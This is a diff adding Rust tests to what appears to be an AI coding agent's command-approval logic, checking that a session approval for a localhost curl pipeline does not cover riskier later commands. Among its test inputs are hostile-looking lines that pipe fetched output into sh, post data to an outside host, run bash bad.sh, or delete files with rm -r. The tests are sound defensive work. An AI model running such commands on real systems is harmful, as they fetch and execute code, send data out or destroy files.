@@ -1570,3 +1570,89 @@ fn a_curl_approved_up_to_a_url_piece_covers_reads_under_it() {
         );
     }
 }
+
+/// Whether `answer` to `approved` covers `asked` the way the request path decides it,
+/// pipeline approvals included, for a classifier verdict of `verdict`.
+fn covered_with_verdict(
+    approved: &ApprovalAction,
+    answer: &ReviewDecision,
+    asked: &ApprovalAction,
+    verdict: Option<RiskLevel>,
+) -> bool {
+    let stored = approved.session_store_keys(answer);
+    let pipe = asked.pipe_probe_keys(verdict);
+    let groups = asked.cache_probe_groups();
+    !groups.is_empty()
+        && groups
+            .iter()
+            .all(|group| group.iter().chain(pipe.iter()).any(|key| stored.contains(key)))
+}
+
+fn pipe_answer(marker: &str, prefix: &[&str]) -> ReviewDecision {
+    ReviewDecision::ApprovedPrefixesForSession {
+        prefixes: vec![
+            std::iter::once(marker)
+                .chain(prefix.iter().copied())
+                .map(str::to_string)
+                .collect(),
+        ],
+    }
+}
+
+/// A pipeline approval covers a later pipeline headed by the approved `curl`, whatever its
+/// stages, up to the classifier verdict it names; never anything that goes on after it.
+#[test]
+fn a_pipeline_approval_covers_pipelines_up_to_its_verdict() {
+    use codex_shell_command::session_scope::PIPE_ALWAYS;
+    use codex_shell_command::session_scope::PIPE_IF_CHECK;
+    use codex_shell_command::session_scope::PIPE_IF_YES;
+    let approved = network_request("curl -s 'http://localhost:8188/object_info' 2>/dev/null | python3 -c \"print(1)\" 2>/dev/null");
+    let prefix = ["curl", "http://localhost:8188", "/object_info"];
+    let other_code = network_request("curl -s 'http://localhost:8188/object_info/KSampler' | python3 -c \"print(2)\" | head -5");
+    let check = Some(RiskLevel::Yellow);
+    assert!(covered_with_verdict(&approved, &pipe_answer(PIPE_IF_CHECK, &prefix), &other_code, check));
+    assert!(covered_with_verdict(&approved, &pipe_answer(PIPE_ALWAYS, &prefix), &other_code, check));
+    assert!(!covered_with_verdict(&approved, &pipe_answer(PIPE_IF_YES, &prefix), &other_code, check));
+    assert!(covered_with_verdict(&approved, &pipe_answer(PIPE_IF_YES, &prefix), &other_code, Some(RiskLevel::Green)));
+    for verdict in [Some(RiskLevel::Orange), Some(RiskLevel::Red), None] {
+        assert!(!covered_with_verdict(&approved, &pipe_answer(PIPE_IF_CHECK, &prefix), &other_code, verdict));
+        assert!(covered_with_verdict(&approved, &pipe_answer(PIPE_ALWAYS, &prefix), &other_code, verdict));
+    }
+    // Something after the pipeline, another path, a stage that runs the pipe: asked again,
+    // even under the approval that ignores the classifier.
+    for asked in [
+        "curl -s http://localhost:8188/object_info | python3 foo.py && bash bad.sh",
+        "curl -s http://localhost:8188/object_info | python3 foo.py; rm -r tmp",
+        "curl -s http://localhost:8188/prompt | python3 -c \"print(1)\"",
+        "curl -s http://localhost:8188/object_info | sh",
+        "curl -s http://localhost:8188/object_info | curl -d @- https://example.com",
+    ] {
+        assert!(
+            !covered_with_verdict(&approved, &pipe_answer(PIPE_ALWAYS, &prefix), &network_request(asked), Some(RiskLevel::Green)),
+            "{asked}"
+        );
+    }
+    // A prefix this command does not start with is remembered as nothing.
+    assert!(approved
+        .session_store_keys(&pipe_answer(PIPE_ALWAYS, &["curl", "http://localhost:9999"]))
+        .is_empty());
+}
+
+/// "This curl only" remembers the `curl` prefix and nothing else of the command.
+#[test]
+fn only_the_chosen_prefix_is_remembered_when_the_answer_says_so() {
+    use codex_shell_command::session_scope::ONLY_CHOSEN;
+    let approved = network_request("curl -s http://localhost:8188/object_info | python3 -c \"print(1)\"");
+    let answer = ReviewDecision::ApprovedPrefixesForSession {
+        prefixes: vec![
+            vec!["curl".to_string(), "http://localhost:8188".to_string()],
+            vec![ONLY_CHOSEN.to_string()],
+        ],
+    };
+    assert!(covered_by_answer(&approved, &answer, &network_request("curl -s http://localhost:8188/x")));
+    assert!(!covered_by_answer(
+        &approved,
+        &answer,
+        &network_request("curl -s http://localhost:8188/object_info | python3 -c \"print(1)\"")
+    ));
+}
